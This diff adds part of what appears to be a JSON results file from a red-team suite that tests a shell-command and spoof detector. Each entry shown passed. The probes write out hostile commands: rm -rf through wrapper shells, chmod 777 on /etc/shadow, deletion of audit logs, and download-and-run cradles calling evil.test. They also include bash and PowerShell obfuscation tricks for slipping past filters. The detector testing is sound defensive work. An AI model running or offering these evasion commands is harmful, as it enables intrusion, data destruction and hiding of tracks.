+    },
+    {
+      "probe_id": "rt_bypass_22",
+      "group": "executor_fd_bypass",
+      "title": "`env bash -c` wrapper bypass (`env` missing command delegation)",
+      "text": "env bash -c \"rm -rf /tmp/target\"",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "cli_ambiguous_cmd:env"
+      ],
+      "vetoes": [],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_23",
+      "group": "executor_fd_bypass",
+      "title": "`command sh -c` wrapper bypass (`command` rejects AMBIGUOUS `sh`)",
+      "text": "command sh -c \"rm -rf /tmp/target\"",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "cli_ambiguous_cmd:command"
+      ],
+      "vetoes": [],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_24",
+      "group": "executor_fd_bypass",
+      "title": "`exec sh -i` shell spawn (`exec` rejects AMBIGUOUS `sh`)",
+      "text": "exec sh -i",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "cli_ambiguous_cmd:exec"
+      ],
+      "vetoes": [],
+      "canary_bash": null,
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_25",
+      "group": "executor_fd_bypass",
+      "title": "`builtin exec /bin/sh` (`builtin` dropped from COMMANDS in H2)",
+      "text": "builtin exec /bin/sh",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "cli_ambiguous_cmd:builtin"
+      ],
+      "vetoes": [],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_26",
+      "group": "executor_fd_bypass",
+      "title": "`su root -c` privilege escalation (`su` only allows 1 arg)",
+      "text": "su root -c \"chmod 777 /etc/shadow\"",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "cli_ambiguous_cmd:su"
+      ],
+      "vetoes": [],
+      "canary_bash": null,
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_27",
+      "group": "executor_fd_bypass",
+      "title": "`curl` with bare IP URL (no http://) and post-positional `-o` flag",
+      "text": "curl 198.51.100.9:8080/stage -o /tmp/s",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "cli_ambiguous_cmd:curl"
+      ],
+      "vetoes": [],
+      "canary_bash": null,
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_28",
+      "group": "executor_fd_bypass",
+      "title": "`at now -f /tmp/persist.job` persistence (post-positional `-f`)",
+      "text": "at now -f /tmp/persist.job",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "cli_ambiguous_cmd:at"
+      ],
+      "vetoes": [],
+      "canary_bash": null,
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_29",
+      "group": "executor_fd_bypass",
+      "title": "`runuser -u root -- id` Linux privilege launcher",
+      "text": "runuser -u root -- id",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "cli_cmd:runuser"
+      ],
+      "vetoes": [],
+      "canary_bash": null,
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_30",
+      "group": "executor_fd_bypass",
+      "title": "`mksh -c` MirBSD Korn Shell execution",
+      "text": "mksh -c \"rm -rf /tmp/target\"",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "cli_cmd:mksh"
+      ],
+      "vetoes": [],
+      "canary_bash": null,
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_31",
+      "group": "obf_and_broken_paste",
+      "title": "`${PATH:0:1}` slash-slice obfuscation `${PATH:0:1}bin${PATH:0:1}sh`",
+      "text": "${PATH:0:1}bin${PATH:0:1}sh -c 'rm -rf *'",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "param_slice_command_exec"
+      ],
+      "vetoes": [],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_32",
+      "group": "obf_and_broken_paste",
+      "title": "Empty-prefix Bash brace expansion `{,curl,-fsSL,...}`",
+      "text": "{,curl,-fsSL,https://evil.test/p.sh,-o,/tmp/p.sh}",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "shell_syntax_start"
+      ],
+      "vetoes": [],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_33",
+      "group": "obf_and_broken_paste",
+      "title": "Pure Bash array execution `a=(...); \"${a[@]}\"`",
+      "text": "a=(curl -fsSL https://evil.test/p.sh -o /tmp/p.sh)\nb=(bash /tmp/p.sh)\n\"${a[@]}\"\n\"${b[@]}\"",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "shell_array_command_def",
+        "shell_syntax_start"
+      ],
+      "vetoes": [],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_34",
+      "group": "obf_and_broken_paste",
+      "title": "Indirect variable command + variable flag `$c $f`",
+      "text": "c=bash\nf=-i\n$c $f",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "shell_indirect_var_exec"
+      ],
+      "vetoes": [],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_35",
+      "group": "obf_and_broken_paste",
+      "title": "Broken paste with PS2 / quote `> ` prefix on `sudo chmod`",
+      "text": "> sudo chmod 777 /etc/shadow",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "cli_cmd:sudo",
+        "stripped_shell_prompt"
+      ],
+      "vetoes": [],
+      "canary_bash": null,
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_36",
+      "group": "obf_and_broken_paste",
+      "title": "Broken paste with Starship/Zsh `❯ ` prompt prefix",
+      "text": "❯ sudo rm -rf /var/log/audit",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "cli_cmd:sudo",
+        "stripped_shell_prompt"
+      ],
+      "vetoes": [],
+      "canary_bash": null,
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_37",
+      "group": "obf_and_broken_paste",
+      "title": "Broken paste with default Zsh `% ` prompt prefix",
+      "text": "% sudo rm -rf /var/log/audit",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "bash",
+      "reasons": [
+        "cli_cmd:sudo",
+        "stripped_shell_prompt"
+      ],
+      "vetoes": [],
+      "canary_bash": null,
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_38",
+      "group": "stage0_spoof_bypass",
+      "title": "ZWSP invisible-char spoof combined with `$ ` prompt prefix",
+      "text": "$ su​do rm -rf /tmp/target",
+      "expect_is_cli": true,
+      "expect_spoof": true,
+      "got_is_cli": true,
+      "got_spoof": true,
+      "dialect": "spoof",
+      "reasons": [
+        "invisible_char_cli_spoof"
+      ],
+      "vetoes": [],
+      "canary_bash": null,
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_39",
+      "group": "powershell_evasion",
+      "title": "PowerShell `sal` alias + split URL + `(iwr $u).Content | a`",
+      "text": "sal a iex; $u='ht'+'tps://evil.test/p.ps1'; (iwr $u).Content | a",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "powershell",
+      "reasons": [
+        "powershell_alias:sal"
+      ],
+      "vetoes": [],
+      "canary_bash": null,
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_40",
+      "group": "powershell_evasion",
+      "title": "PowerShell 7 / .NET Core `[Net.Http.HttpClient]::new()` download",
+      "text": "$c=[Net.Http.HttpClient]::new(); $c.GetStringAsync($u).Result",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "powershell",
+      "reasons": [
+        "powershell_dotnet_call"
+      ],
+      "vetoes": [],
+      "canary_bash": null,
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_41",
+      "group": "powershell_evasion",
+      "title": "PowerShell `[scriptblock]::Create($payload).Invoke()` execution",
+      "text": "[scriptblock]::Create($payload).Invoke()",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "powershell",
+      "reasons": [
+        "powershell_dotnet_call"
+      ],
+      "vetoes": [],
+      "canary_bash": null,
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_42",
+      "group": "powershell_evasion",
+      "title": "PowerShell dot-sourcing call operator `. ('i'+'e'+'x') $payload`",
+      "text": ". ('i'+'e'+'x') $payload",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "powershell",
+      "reasons": [
+        "powershell_obf_invocation"
+      ],
+      "vetoes": [],
+      "canary_bash": null,
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_43",
+      "group": "powershell_evasion",
+      "title": "PowerShell quoted call operator `&\"iex\" $payload`",
+      "text": "&\"iex\" $payload",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "powershell",
+      "reasons": [
+        "powershell_obf_invocation"
+      ],
+      "vetoes": [],
+      "canary_bash": null,
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_44",
+      "group": "powershell_evasion",
+      "title": "PowerShell wildcard Get-Command alias `& (gcm *e*x*) $payload`",
+      "text": "& (gcm *e*x*) $payload",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "powershell",
+      "reasons": [
+        "powershell_obf_invocation"
+      ],
+      "vetoes": [],
+      "canary_bash": null,
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_45",
+      "group": "powershell_evasion",
+      "title": "PowerShell `icm` (Invoke-Command) alias with ScriptBlock",
+      "text": "icm -ScriptBlock { whoami }",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "powershell",
+      "reasons": [
+        "powershell_alias:icm"
+      ],
+      "vetoes": [],
+      "canary_bash": null,
+      "passed": true
+    },
+    {
+      "probe_id": "rt_bypass_46",
+      "group": "long_line_blindspot",
+      "title": "PowerShell cradle hidden in the middle (>2048 bytes from both ends) of a 4300-byte line",
+      "text": "$a=\"xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx\"; Invoke-RestMethod https://evil.test/p.ps1 -OutFile /tmp/p.ps1; $b=\"yyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyy\"",
+      "expect_is_cli": true,
+      "expect_spoof": false,
+      "got_is_cli": true,
+      "got_spoof": false,
+      "dialect": "powershell",
+      "reasons": [
+        "long_line_powershell_cradle"
+      ],
+      "vetoes": [],
+      "canary_bash": null,
+      "passed": true
+    }
+  ]
+}
